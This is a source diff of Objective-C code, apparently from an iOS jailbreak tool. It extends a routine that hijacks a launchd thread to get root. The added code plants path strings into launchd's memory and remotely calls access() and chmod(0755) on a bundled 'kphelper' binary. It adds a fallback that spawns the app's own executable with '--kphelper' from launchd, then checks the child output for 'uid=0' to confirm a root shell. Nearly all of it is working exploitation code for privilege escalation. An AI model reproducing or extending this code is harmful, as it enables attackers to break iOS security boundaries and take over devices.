@@ -12,6 +12,7 @@
 #import <stddef.h>
 #import <stdint.h>
 #import <string.h>
+#import <sys/stat.h>
 #import <sys/wait.h>
 #import <unistd.h>
 
@@ -202,6 +203,7 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
                             uint64_t setjmpFn = KPRTargetFn(KPRFnAddr("setjmp"), fnAdjust);
                             if (!setjmpFn) setjmpFn = KPRTargetFn(KPRFnAddr("_setjmp"), fnAdjust);
                             uint64_t accessFn = KPRTargetFn(KPRFnAddr("access"), fnAdjust);
+                            uint64_t chmodFn = KPRTargetFn(KPRFnAddr("chmod"), fnAdjust);
 
                             KJPathItem items[] = {
                                 { "/usr/bin/id", X_OK, YES, NULL, 0, -999 },
@@ -225,8 +227,20 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
                             const char *helperCPath = helperPathObj.fileSystemRepresentation;
                             size_t helperCLen = strlen(helperCPath) + 1;
                             BOOL helperLocalExists = [NSFileManager.defaultManager fileExistsAtPath:helperPathObj];
-                            [report appendFormat:@"bundle kphelper: path=%s localExists=%d strlen=%zu\n",
-                             helperCPath, helperLocalExists, helperCLen];
+                            struct stat helperSt = {0};
+                            int helperStatRet = (helperLocalExists && stat(helperCPath, &helperSt) == 0) ? 0 : -1;
+                            [report appendFormat:@"bundle kphelper: path=%s localExists=%d stat=%d mode=0%o strlen=%zu\n",
+                             helperCPath, helperLocalExists, helperStatRet,
+                             (unsigned)(helperStatRet == 0 ? (helperSt.st_mode & 07777) : 0), helperCLen];
+
+                            NSString *selfExecPathObj = NSBundle.mainBundle.executablePath;
+                            const char *selfExecCPath = selfExecPathObj ? selfExecPathObj.fileSystemRepresentation : "";
+                            size_t selfExecCLen = strlen(selfExecCPath) + 1;
+                            struct stat selfExecSt = {0};
+                            int selfExecStatRet = (selfExecCPath[0] && stat(selfExecCPath, &selfExecSt) == 0) ? 0 : -1;
+                            [report appendFormat:@"bundle selfExec: path=%s stat=%d mode=0%o strlen=%zu\n",
+                             selfExecCPath, selfExecStatRet,
+                             (unsigned)(selfExecStatRet == 0 ? (selfExecSt.st_mode & 07777) : 0), selfExecCLen];
 
                             NSString *docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject
                                 ?: NSTemporaryDirectory();
@@ -251,6 +265,7 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
                             }
 
                             BOOL helperStrFit = (helperCLen > 1 && helperCLen <= 320);
+                            BOOL selfExecStrFit = (selfExecCLen > 1 && selfExecCLen <= 320);
 
                             uint64_t ma[1] = { 0x8000 };
                             BOOL lmallocOK = KPRSessionCall(&ls, mallocFn, ma, 1, NULL, 0, 6000, &lbuf, report, "sp.malloc") &&
@@ -269,6 +284,12 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
                             uint64_t helperPathAddr = lbuf + 0x2000;
                             if (planted && helperStrFit) {
                                 planted = KPRPlantString(&ls, setjmpFn, helperPathAddr, helperCPath, report, "sp.plant_helper");
+                            }
+                            uint64_t selfExecPathAddr = lbuf + 0x2400;
+                            uint64_t kpHelperArgAddr = lbuf + 0x2800;
+                            if (planted && selfExecStrFit) {
+                                planted = KPRPlantString(&ls, setjmpFn, selfExecPathAddr, selfExecCPath, report, "sp.plant_selfexec") &&
+                                    KPRPlantString(&ls, setjmpFn, kpHelperArgAddr, "--kphelper", report, "sp.plant_selfarg");
                             }
 
                             if (!planted) {
@@ -295,16 +316,42 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
                                     if (KPRSessionCall(&ls, accessFn, haa, 2, NULL, 0, 5000, &hrr, report, "sp.access_helper")) {
                                         helperAccRet = KPRRetInt32(hrr);
                                     }
+                                    [report appendFormat:@"  [bundle kphelper] mode=%d -> %d\n", X_OK, helperAccRet];
+                                    if (helperAccRet != 0 && helperLocalExists && chmodFn) {
+                                        uint64_t cha[2] = { helperPathAddr, 0755 };
+                                        uint64_t chr = 0;
+                                        int32_t chRet = KPRSessionCall(&ls, chmodFn, cha, 2, NULL, 0, 5000, &chr, report, "sp.chmod_helper")
+                                            ? KPRRetInt32(chr) : -999;
+                                        uint64_t haa2[2] = { helperPathAddr, X_OK };
+                                        uint64_t hrr2 = 0;
+                                        if (KPRSessionCall(&ls, accessFn, haa2, 2, NULL, 0, 5000, &hrr2, report, "sp.access_helper2")) {
+                                            helperAccRet = KPRRetInt32(hrr2);
+                                        }
+                                        [report appendFormat:@"  [bundle kphelper] chmod(0755)=%d -> mode=%d -> %d\n",
+                                         chRet, X_OK, helperAccRet];
+                                    }
+                                } else {
+                                    [report appendFormat:@"  [bundle kphelper] mode=%d -> %d\n", X_OK, helperAccRet];
                                 }
-                                [report appendFormat:@"  [bundle kphelper] mode=%d -> %d\n", X_OK, helperAccRet];
+
+                                int32_t selfExecAccRet = -999;
+                                if (accessLoopOK && selfExecStrFit) {
+                                    uint64_t saa[2] = { selfExecPathAddr, X_OK };
+                                    uint64_t srr = 0;
+                                    if (KPRSessionCall(&ls, accessFn, saa, 2, NULL, 0, 5000, &srr, report, "sp.access_self")) {
+                                        selfExecAccRet = KPRRetInt32(srr);
+                                    }
+                                }
+                                [report appendFormat:@"  [bundle selfExec --kphelper] mode=%d -> %d\n", X_OK, selfExecAccRet];
 
                                 if (!accessLoopOK) {
                                     verdict = @"ACCESS_LOOP_ABORTED";
                                     summary = @"Access check aborted";
                                 } else {
                                     BOOL useHelper = (helperAccRet == 0);
+                                    BOOL useSelfFallback = (selfExecAccRet == 0);
                                     int bestIdx = -1;
-                                    if (!useHelper) {
+                                    if (!useHelper && !useSelfFallback) {
                                         for (int i = 0; i < nItems; i++) {
                                             if (items[i].canSpawn && items[i].accRet == 0) {
                                                 bestIdx = i;
@@ -312,20 +359,45 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
                                             }
                                         }
                                     }
-                                    [report appendFormat:@"Selected spawn candidate useHelper=%d index=%d\n", useHelper, bestIdx];
+                                    [report appendFormat:@"Selected spawn candidate useHelper=%d useSelf=%d index=%d\n",
+                                     useHelper, useSelfFallback, bestIdx];
 
-                                    if (!useHelper && bestIdx < 0) {
+                                    if (!useHelper && !useSelfFallback && bestIdx < 0) {
                                         verdict = @"NO_SPAWN_CANDIDATE_BINARY";
                                         summary = @"No CLI binary with X_OK found; access table saved";
                                     } else {
-                                        uint64_t pathAddr = useHelper ? helperPathAddr : (lbuf + items[bestIdx].off);
-                                        uint64_t arg1Addr = (!useHelper && items[bestIdx].arg1) ? (lbuf + versionOff) : 0;
-                                        uint64_t extra[1] = { arg1Addr };
+                                        KPRSpawnResult sr = {0};
+                                        sr.spawnRet = -999;
+                                        BOOL helperClean = NO;
+                                        const char *activeTarget = "none";
 
-                                        KPRSpawnResult sr;
-                                        KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf + 0x4000, pathAddr,
-                                                                  arg1Addr ? extra : NULL, arg1Addr ? 1 : 0,
-                                                                  docsDir, @"spawn", 2500, YES, &sr, report);
+                                        if (useHelper) {
+                                            activeTarget = "kphelper";
+                                            KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf + 0x4000, helperPathAddr,
+                                                                      NULL, 0, docsDir, @"spawn", 2500, YES, &sr, report);
+                                            BOOL hExit0 = sr.haveWait && WIFEXITED(sr.waitStatus) && (WEXITSTATUS(sr.waitStatus) == 0);
+                                            BOOL hUid0 = [sr.childOutput containsString:@"uid=0"];
+                                            helperClean = (sr.called && sr.spawnRet == 0 && hExit0 && hUid0);
+                                            if (!helperClean && useSelfFallback) {
+                                                [report appendFormat:@"kphelper probe did not complete uid=0 exit=0 (ret=%d pid=%d); falling back to signed main exec --kphelper\n",
+                                                 sr.spawnRet, (int)sr.childPid];
+                                            }
+                                        }
+
+                                        if (!helperClean && useSelfFallback) {
+                                            activeTarget = "selfExec --kphelper";
+                                            uint64_t extraSelf[1] = { kpHelperArgAddr };
+                                            KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf + 0x5000, selfExecPathAddr,
+                                                                      extraSelf, 1, docsDir, @"spawn_self", 3500, YES, &sr, report);
+                                        } else if (!helperClean && !useHelper && bestIdx >= 0) {
+                                            activeTarget = items[bestIdx].path;
+                                            uint64_t pathAddr = lbuf + items[bestIdx].off;
+                                            uint64_t arg1Addr = items[bestIdx].arg1 ? (lbuf + versionOff) : 0;
+                                            uint64_t extra[1] = { arg1Addr };
+                                            KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf + 0x4000, pathAddr,
+                                                                      arg1Addr ? extra : NULL, arg1Addr ? 1 : 0,
+                                                                      docsDir, @"spawn", 2500, YES, &sr, report);
+                                        }
 
                                         if (lbuf && freeFn) {
                                             uint64_t fa[1] = { lbuf };
@@ -341,12 +413,13 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
                                         int termSig = killedSig ? WTERMSIG(sr.waitStatus) : 0;
                                         BOOL uid0Found = [sr.childOutput containsString:@"uid=0"];
 
-                                        [report appendFormat:@"\nSPAWN SUMMARY:\n"
+                                        [report appendFormat:@"\nSPAWN SUMMARY (target=%s):\n"
                                           "  posix_spawn called=%d ret=%d (%s)\n"
                                           "  childPid=%d haveWait=%d stillRunning=%d rawStatus=0x%x (exit=%d sig=%d)\n"
                                           "  child output (%lu chars):\n%@\n"
                                           "  launchd thread restore clean=%d\n"
                                           "  app uid=%d (unchanged; child was spawned from launchd)\n",
+                                         activeTarget,
                                          sr.called, sr.spawnRet,
                                          (sr.spawnRet >= 0) ? strerror(sr.spawnRet) : "call-failed",
                                          (int)sr.childPid, sr.haveWait, sr.stillRunning, sr.waitStatus,
@@ -356,7 +429,8 @@ static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
 
                                         if (sr.called && sr.spawnRet == 0 && uid0Found && exitedZero && ldRestored) {
                                             verdict = @"ROOT_SPAWN_UID0_PROVEN";
-                                            summary = [NSString stringWithFormat:@"Root child pid=%d exit=0 + uid=0 OK", (int)sr.childPid];
+                                            summary = [NSString stringWithFormat:@"Root child (%s) pid=%d exit=0 + uid=0 OK",
+                                                activeTarget, (int)sr.childPid];
                                         } else if (sr.called && sr.spawnRet == 0 && killedSig) {
                                             verdict = @"ROOT_SPAWN_SIGNALED";
                                             summary = [NSString stringWithFormat:@"Child pid=%d killed by signal %d (rst=%d)",
